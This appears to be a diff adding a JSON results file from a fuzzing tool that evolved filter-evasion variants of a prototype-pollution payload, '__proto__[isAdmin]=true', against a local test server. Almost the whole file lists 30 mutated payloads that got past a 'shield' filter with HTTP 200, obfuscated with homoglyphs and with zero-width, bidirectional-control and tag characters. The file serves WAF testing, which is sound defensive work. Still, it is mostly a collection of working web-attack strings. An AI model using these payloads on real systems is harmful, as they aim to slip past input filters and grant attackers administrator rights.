@@ -1,0 +1,1038 @@
+{
+  "target": "http://127.0.0.1:9091",
+  "stats": {
+    "generations": 3,
+    "total_evals": 408,
+    "unique_bypasses": 30,
+    "by_category": {
+      "combining": 18,
+      "enclosed_alphanum": 14,
+      "letterlike": 30,
+      "fullwidth": 9,
+      "zero_width": 7,
+      "math_ops": 6,
+      "tag_chars": 7,
+      "var_sel_bmp": 5,
+      "bidi": 3,
+      "pua": 5,
+      "math_ops_supp": 2,
+      "var_sel_supp": 1,
+      "cjk_compat": 2,
+      "small_form": 2,
+      "math_alphanum": 1
+    },
+    "by_base_class": {
+      "proto-pollute": 30
+    },
+    "history": [
+      {
+        "gen": 0,
+        "avg_fitness": 0.023,
+        "best": 1.0,
+        "unique_bypasses_total": 1,
+        "new_this_gen": 1
+      },
+      {
+        "gen": 1,
+        "avg_fitness": 0.088,
+        "best": 1.0,
+        "unique_bypasses_total": 6,
+        "new_this_gen": 5
+      },
+      {
+        "gen": 2,
+        "avg_fitness": 0.239,
+        "best": 1.0,
+        "unique_bypasses_total": 20,
+        "new_this_gen": 14
+      },
+      {
+        "gen": 3,
+        "avg_fitness": 0.639,
+        "best": 1.0,
+        "unique_bypasses_total": 30,
+        "new_this_gen": 10
+      }
+    ]
+  },
+  "bypasses": [
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "⓶__pro͐to__⅌isAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "__pro͏to__℞isAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "ｵ__pro̵to__ℌisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "zero_width",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "Ⓦ__pro​͝to__ℬisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 40,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_ops",
+          "position": 40,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "∺６⑸__pro̍to__ℳisAdmin]=true≨",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 23,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "__proto︌__℠isAdmin]=tru󠁉e",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "tag_chars",
+          "position": 3,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "Ⓣ󠀵__proto__⅋isAdmin]=true󠀸",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "prefix",
+          "category": "bidi",
+          "position": 2,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "ⓜ‮__proto__℮isAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "math_ops",
+          "position": 5,
+          "replace_char": "="
+        }
+      ],
+      "mutated_payload": "__pro̒to__ⅈisAdmin]⋡true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "pua",
+          "position": 15,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "ﾓ__pro̿to__ⅇisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "enclosed_alphanum",
+          "position": 19,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "／__proto__ℳisAdmin]=true⑻",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "zero_width",
+          "position": 4,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 40,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_ops",
+          "position": 40,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⊩＾⑻__proto__ℰisAdmin]=true​∝",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "pua",
+          "position": 9,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "__proto︎__ℱisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 23,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "__proto__℀isAdmin]=true󠁈",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "zero_width",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "Ⓐ__pro﻿ͦto__ℍisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 23,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "wrap",
+          "category": "math_ops",
+          "position": 2,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "bidi",
+          "position": 4,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "≤__p‮roto︁__ℬisAdmin]=tru󠀍e⋠",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 23,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "math_ops_supp",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "var_sel_supp",
+          "position": 4,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops_supp",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⪖__proto⪈︉__ℓisAdmin]=tru󠁵e󠆻",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "zero_width",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "Ⓤ__pro⁠̗to__℔isAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 23,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "wrap",
+          "category": "cjk_compat",
+          "position": 1,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "鈴__proto︋__ℬisAdmin]=tru󠀳e﨏",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 15,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops_supp",
+          "position": 22,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⩛__proto__ℌisAdm󠁅in]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "suffix",
+          "category": "small_form",
+          "position": 14,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⓾__pro̢to__ⅈisAdmin]=true﹑",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "prefix",
+          "category": "zero_width",
+          "position": 8,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⁠__pro͠to__ⅆisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 13,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        }
+      ],
+      "mutated_payload": "__pro̵to__ℿisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "pua",
+          "position": 9,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "Ａ__pro͕to__ℱisAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "suffix",
+          "category": "enclosed_alphanum",
+          "position": 5,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "ｚ__proͪto__⅃isAdmin]=true⑴",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "prefix",
+          "category": "cjk_compat",
+          "position": 9,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "zero_width",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "Ⓨ﩮__pr‌oto__℠isAdmin]=true",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "pua",
+          "position": 2,
+          "replace_char": "u"
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "insert",
+          "category": "zero_width",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "__pro̥‍to__℄isAdmin]=tre",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "wrap",
+          "category": "math_alphanum",
+          "position": 1,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "𝙮⑼__proͅto__℔isAdmin]=true𝖰",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "small_form",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 40,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_ops",
+          "position": 40,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⋹￙﹒__pro̳to__ℾisAdmin]=true﹜≾",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "enclosed_alphanum",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 5,
+          "replace_char": "["
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 40,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_ops",
+          "position": 40,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "bidi",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⊘ﾄ⒂__pro̹to__ℌisAdmin]=true≷‭",
+      "fitness": 1.0,
+      "shield_http": 200
+    }
+  ]
+}
